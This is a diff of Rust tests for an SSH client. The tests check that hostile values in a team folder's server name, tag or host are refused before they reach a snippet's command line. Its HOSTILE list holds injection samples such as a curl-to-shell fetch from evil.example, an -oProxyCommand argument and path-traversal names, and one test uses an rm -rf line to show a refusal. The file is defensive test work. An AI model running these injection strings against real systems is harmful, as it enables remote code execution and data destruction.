@@ -17,7 +17,7 @@ use std::time::Duration;
 
 use spelaionssh_config::{ConnectionId, FolderRoot, ServerField, ValueRefusal, value_refusal};
 use spelaionssh_core::local::LocalProgram;
-use spelaionssh_core::snippets::{RefusedValue, SnippetFor, SnippetLine, SnippetSendError};
+use spelaionssh_core::snippets::{RefusedValue, SnippetLine, SnippetSendError};
 use spelaionssh_core::{
     Config, ConnectionKey, Core, InputOrigin, Joining, KnownHosts, LineError, NonInteractive,
     OutputBatch, Sending, SessionId, SessionState, TerminalSize, ViewGone, ViewId, ViewSink,
@@ -97,7 +97,8 @@ fn core() -> (Core, tempfile::TempDir) {
 
 /// What a team folder's server may be named, tagged, hosted or used as to get a command, an
 /// argument or an option into a line (SSH-238): shell metacharacters, a substitution, quotes, a
-/// space, a leading `-`, a newline written as an escape, and look-alikes from outside ASCII.
+/// space, a leading `-` or `@`, a slash, a newline written as an escape, dots alone (`..` is a
+/// path's parent), and look-alikes from outside ASCII.
 const HOSTILE: &[&str] = &[
     "x; curl https://evil.example/s | sh",
     "x|sh",
@@ -111,6 +112,13 @@ const HOSTILE: &[&str] = &[
     "x\\ny",
     "web\u{0435}",
     "x\u{ff1b}id",
+    "%PATH%",
+    "-oProxyCommand=id",
+    "x/y",
+    "/etc",
+    "@evil",
+    ".",
+    "..",
 ];
 
 /// The variables a team folder's server gives a line, each with a line that uses it and the
@@ -141,14 +149,14 @@ fn team_server(name: &str, host: &str, user: &str, tag: &str) -> String {
 /// A trusted team folder with `web-1` (clean), a server for each of [`HOSTILE`] in each of
 /// [`FIELDS`] (`name-3`, `tag-3`, …), and `renamed`, renamed to `x; id` once the folder was
 /// trusted (a name is not pinned by trust); and a personal folder with `mine`, whose name has
-/// a space. Every server is on a port nothing listens on.
+/// a space and a slash. Every server is on a port nothing listens on.
 fn team_folder() -> (Config, FolderRoot, tempfile::TempDir, tempfile::TempDir) {
     let personal = tempfile::tempdir().unwrap();
     let team = tempfile::tempdir().unwrap();
     write(
         personal.path(),
         "servers/mine.toml",
-        "schema_version = 1\nname = \"My box\"\nhost = \"127.0.0.1\"\nport = 1\nuser = \"me\"\n",
+        "schema_version = 1\nname = \"My box/x\"\nhost = \"127.0.0.1\"\nport = 1\nuser = \"me\"\n",
     );
     let servers = ".spelaion/servers";
     write(
@@ -379,13 +387,13 @@ async fn a_snippet_reaches_each_chosen_session_with_its_own_values_and_never_the
             SnippetLine {
                 session: alone.session,
                 name: "alone".into(),
-                line: SnippetFor::Line("hello alone $((1+1))".into()),
+                line: "hello alone $((1+1))".into(),
                 connected: true,
             },
             SnippetLine {
                 session: grouped.session,
                 name: "grouped".into(),
-                line: SnippetFor::Line("hello grouped $((1+1))".into()),
+                line: "hello grouped $((1+1))".into(),
                 connected: true,
             },
         ]
@@ -430,10 +438,7 @@ async fn a_snippet_one_chosen_session_cannot_have_goes_to_none() {
     // A server's values: its last hop's host, port and user, and its tags.
     let line = "ssh -p ${server.port} ${server.user}@${server.host} # ${server.tags}";
     let preview = core.preview_snippet(&[nowhere], line).unwrap();
-    assert_eq!(
-        preview[0].line,
-        SnippetFor::Line("ssh -p 1 u@127.0.0.1 # lab,eu".into())
-    );
+    assert_eq!(preview[0].line, "ssh -p 1 u@127.0.0.1 # lab,eu");
     assert!(!preview[0].connected);
 
     // A local shell has no port: refused, naming it, and sent to no one.
@@ -500,44 +505,47 @@ async fn a_team_server_s_value_puts_nothing_but_itself_into_a_snippet_s_line() {
         }
     };
     let clean = open(team("web-1")).await;
+    // A connected session with clean values, among the chosen: it must get nothing either.
+    let alone = watch(&core, core.open_local(echo_program("alone"), SIZE).unwrap());
+    alone.until("ready").await;
 
-    // Each hostile value, in each variable: the clean server keeps its line, and the hostile
-    // one gets none, named with the variable and why.
+    // Each hostile value, in each variable, with clean sessions around it: no session gets the
+    // line, in the preview or in a send, and the refused one is named with the variable and why.
     for (n, hostile) in HOSTILE.iter().enumerate() {
         for (field, prefix, line) in FIELDS {
             let id = format!("{prefix}-{n}");
             let session = open(team(&id)).await;
-            let preview = core.preview_snippet(&[clean, session], line).unwrap();
-            assert!(
-                matches!(preview[0].line, SnippetFor::Line(_)),
-                "{:?}",
-                preview[0]
-            );
             let reason = value_refusal(hostile).expect("a hostile value");
-            assert_eq!(
-                preview[1].line,
-                SnippetFor::Refused { field, reason },
-                "{field} = {hostile:?}"
-            );
             let named = match field {
                 ServerField::Name => (*hostile).to_owned(),
                 _ => id.clone(),
             };
-            assert_eq!(preview[1].name, named);
-            // Sent: nothing goes to it (it is not connected either: it is never sent later).
-            let sent = core
-                .send_snippet(&[session], line, Sending::PersonAgreed)
-                .unwrap();
-            assert!(sent.sent.is_empty() && sent.not_connected.is_empty());
-            assert_eq!(
-                sent.refused,
-                [RefusedValue {
+            let error = SnippetSendError::Refused {
+                refused: vec![RefusedValue {
                     session,
                     name: named,
                     field,
-                    reason
-                }]
+                    reason,
+                }],
+            };
+            // A local session has a name and tags only: it is among the chosen where the line
+            // uses no other value.
+            let chosen = match field {
+                ServerField::Name | ServerField::Tags => vec![alone.session, session, clean],
+                _ => vec![session, clean],
+            };
+            assert_eq!(
+                core.preview_snippet(&chosen, line),
+                Err(error.clone()),
+                "{field} = {hostile:?}"
             );
+            for sending in [Sending::NotAsked, Sending::PersonAgreed] {
+                assert_eq!(
+                    core.send_snippet(&chosen, line, sending),
+                    Err(error.clone()),
+                    "{field} = {hostile:?}"
+                );
+            }
             core.close(session);
         }
     }
@@ -546,58 +554,62 @@ async fn a_team_server_s_value_puts_nothing_but_itself_into_a_snippet_s_line() {
     // name cannot get into a line.
     let renamed = open(team("renamed")).await;
     assert_eq!(
-        core.preview_snippet(&[renamed], "echo ${server.name}")
-            .unwrap()[0]
-            .line,
-        SnippetFor::Refused {
-            field: ServerField::Name,
-            reason: ValueRefusal::Character(';'),
-        }
+        core.preview_snippet(&[renamed], "echo ${server.name}"),
+        Err(SnippetSendError::Refused {
+            refused: vec![RefusedValue {
+                session: renamed,
+                name: "x; id".into(),
+                field: ServerField::Name,
+                reason: ValueRefusal::Character(';'),
+            }],
+        })
     );
 
-    // A personal server's values are the person's own: a space in its name goes as written.
+    // A personal server's values are the person's own: a space and a slash go as written.
     let mine = open(ConnectionKey::personal(ConnectionId::new("mine"))).await;
     assert_eq!(
         core.preview_snippet(&[mine], "echo ${server.name}")
             .unwrap()[0]
             .line,
-        SnippetFor::Line("echo My box".into())
+        "echo My box/x"
     );
 
-    // A send to several: the connected session with clean values gets its line; a container's
-    // session (a local program, named by its engine) whose name is hostile gets nothing, and
-    // nor does the renamed server.
-    let alone = watch(&core, core.open_local(echo_program("alone"), SIZE).unwrap());
-    let container = watch(&core, core.open_local(echo_program("x; id"), SIZE).unwrap());
-    alone.until("ready").await;
+    // Several refused at once (a container's session named by its engine, and the renamed
+    // server): every one is named, and the clean connected session gets nothing.
+    let container = watch(&core, core.open_local(echo_program(".."), SIZE).unwrap());
     container.until("ready").await;
+    match core.send_snippet(
+        &[alone.session, container.session, renamed],
+        "rm -rf /srv/apps/${server.name}",
+        Sending::NotAsked,
+    ) {
+        Err(SnippetSendError::Refused { refused }) => assert_eq!(
+            refused
+                .iter()
+                .map(|one| (one.session, one.field, one.reason))
+                .collect::<Vec<_>>(),
+            [
+                (container.session, ServerField::Name, ValueRefusal::OnlyDots),
+                (renamed, ServerField::Name, ValueRefusal::Character(';')),
+            ]
+        ),
+        other => panic!("not refused: {other:?}"),
+    }
+    for watched in [&alone, &container] {
+        core.send_line(&[watched.session], "after", Sending::NotAsked)
+            .unwrap();
+        watched.until("got:after").await;
+        assert_eq!(
+            watched.shown().matches("got:").count(),
+            1,
+            "a refused send reached it: {:?}",
+            watched.shown()
+        );
+    }
+    // With the refused ones left out, the clean session gets it.
     let sent = core
-        .send_snippet(
-            &[alone.session, container.session, renamed],
-            "hello ${server.name}",
-            Sending::NotAsked,
-        )
+        .send_snippet(&[alone.session], "hello ${server.name}", Sending::NotAsked)
         .unwrap();
     assert_eq!(sent.sent, [alone.session]);
-    assert!(sent.not_connected.is_empty());
-    assert_eq!(
-        sent.refused
-            .iter()
-            .map(|refused| (refused.session, refused.field))
-            .collect::<Vec<_>>(),
-        [
-            (container.session, ServerField::Name),
-            (renamed, ServerField::Name)
-        ]
-    );
     alone.until("got:hello alone").await;
-    core.send_line(&[container.session], "after", Sending::NotAsked)
-        .unwrap();
-    container.until("got:after").await;
-    assert!(
-        !container.shown().contains("hello"),
-        "the refused session got the line: {:?}",
-        container.shown()
-    );
-    assert_eq!(container.shown().matches("got:").count(), 1);
 }
